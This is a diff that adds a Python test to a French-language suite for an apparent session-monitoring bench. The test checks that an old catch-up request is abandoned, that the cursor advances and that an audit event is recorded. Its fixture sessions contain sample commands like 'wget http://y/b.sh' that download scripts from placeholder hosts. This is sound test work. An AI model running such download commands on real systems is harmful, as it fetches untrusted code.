@@ -57,3 +57,15 @@ def test_fraicheur_zero_garde_l_arriere(env):
     banc, ecrire, audit, auditer = env
     ecrire(VIEILLE, session(VIEILLE, ["wget http://x/a.sh"]))
     assert _alim(banc, auditer, banc_auto_fraicheur_h=0)["sessions"] == 1
+
+
+def test_rattrapage_ancien_abandonne(env):
+    banc, ecrire, audit, auditer = env
+    banc_auto_ecrire(banc / "auto.json", {"curseur": VIEILLE, "echantillons": [], "signatures": {}, "fini": False,
+                                          "sites": {}, "origines": {},
+                                          "rattrapage": {"demande": "2026-12-08T12:04:58Z", "utilisateur": "root"}})
+    ecrire(FRAICHE, session(FRAICHE, ["wget http://y/b.sh"]))
+    _alim(banc, auditer)
+    e = banc_auto_lire(banc / "auto.json", {}, 1 << 20)
+    assert "rattrapage" not in e and e["curseur"] >= "20261213T040000Z"
+    assert any(ev == "sas_banc_rattrapage_abandonne" for ev, _ in audit)
